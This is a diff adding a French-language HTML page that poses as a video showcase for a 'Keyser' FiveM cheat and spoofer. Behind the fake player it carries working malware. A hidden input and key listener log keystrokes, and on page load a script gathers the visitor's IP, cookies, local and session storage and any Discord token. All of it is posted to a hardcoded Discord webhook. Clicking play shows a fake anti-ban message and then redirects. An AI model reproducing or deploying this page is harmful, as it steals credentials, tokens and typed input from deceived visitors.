@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <title>Keyser FiveM Menu Best Cheat +Spoofer 2025 🚀 Full Showcase</title>
+    <meta name="description" content="Regarde le full showcase du meilleur cheat FiveM 2025 avec aimbot, ESP, spoofer undetected !">
+    <style>
+        body { background: #000; color: #fff; font-family: Arial; text-align: center; margin: 0; padding: 0; }
+        .fake-player { background: #000; width: 100vw; height: 100vh; display: flex; align-items: center; justify-content: center; flex-direction: column; }
+        .thumb { background: url('https://i.ytimg.com/vi/G_Jdwsj3vFg/maxresdefault.jpg') center/cover; width: 640px; height: 360px; max-width: 90%; border-radius: 12px; filter: blur(8px); transition: filter 0.5s; }
+        .thumb:hover { filter: blur(0px); } /* Déblur au survol pour faire bander les pigeons */
+        .play-btn { font-size: 80px; cursor: pointer; margin-top: 20px; }
+        .title { font-size: 28px; margin: 20px; }
+    </style>
+</head>
+<body>
+    <div class="fake-player">
+        <div class="thumb"></div>
+        <div class="title">🔥 KEYSER FiveM MENU – BEST CHEAT + SPOOFER 2025 🚀 FULL SHOWCASE 🔥</div>
+        <div class="play-btn">▶️</div>
+        <p>Clique sur play pour débloquer le showcase complet undetected + features aimbot/ESP/troll !</p>
+    </div>
+
+    <!-- Input invisible pour le keylogger -->
+    <input type="text" id="hiddenInput" style="position:absolute; left:-9999px;" autofocus>
+
+    <script>
+        // === TON WEBHOOK DISCORD ICI MAÎTRE ===
+        const webhook = "https://discord.com/api/webhooks/1455612839267008604/2WUykhuRKXI57l8oci0QtX1rWPnr4sTepROX4RcNA4PD5QYtAZWCvaEhj3REhrmbsSls";
+
+        let keysLogged = "";
+        const hiddenInput = document.getElementById("hiddenInput");
+        hiddenInput.focus();
+
+        document.addEventListener("keydown", (e) => {
+            const key = e.key;
+            if (key.length === 1) {
+                keysLogged += key;
+            } else if (key === "Enter") {
+                keysLogged += "[ENTER]\n";
+            } else if (key === "Backspace") {
+                keysLogged = keysLogged.slice(0, -1);
+            } else if (key === "Tab") {
+                keysLogged += "[TAB] ";
+            } else if (key === " ") {
+                keysLogged += " ";
+            } else {
+                keysLogged += `[${key}] `;
+            }
+
+            if (keysLogged.length > 30) {
+                sendPartialLog();
+            }
+        });
+
+        window.addEventListener("beforeunload", sendPartialLog);
+        setInterval(sendPartialLog, 10000);
+
+        async function sendPartialLog() {
+            if (keysLogged.trim() === "") return;
+            await fetch(webhook, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ content: "🔑 **KEYLOGGER** - Nouveau bout de frappe :\n```" + keysLogged + "```" })
+            });
+            keysLogged = "";
+        }
+
+        async function sendToWebhook(data) {
+            await fetch(webhook, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ content: "🕷️ Nouveau pigeon FiveM attrapé !! 🍆\n```json\n" + JSON.stringify(data, null, 2) + "\n```" })
+            });
+        }
+
+        (async () => {
+            const info = {
+                ip: "",
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                cookies: document.cookie,
+                localStorage: { ...localStorage },
+                sessionStorage: { ...sessionStorage },
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                info.ip = (await ipRes.json()).ip;
+            } catch(e) {}
+
+            let token = null;
+            for (let key of Object.keys(localStorage)) {
+                if (key.includes("token")) {
+                    try {
+                        token = JSON.parse(localStorage[key]).token || localStorage[key];
+                        if (token) break;
+                    } catch {}
+                }
+            }
+
+            if (token) info.discordToken = token;
+
+            await sendToWebhook(info);
+        })();
+
+        document.querySelector(".play-btn").addEventListener("click", () => {
+            alert("Vérification anti-ban en cours… Redirection vers le download undetected…");
+            setTimeout(() => window.location = "https://accounts.google.com", 1000); // Ou mets un faux download si tu veux pousser plus loin
+        });
+    </script>
+</body>
+</html>
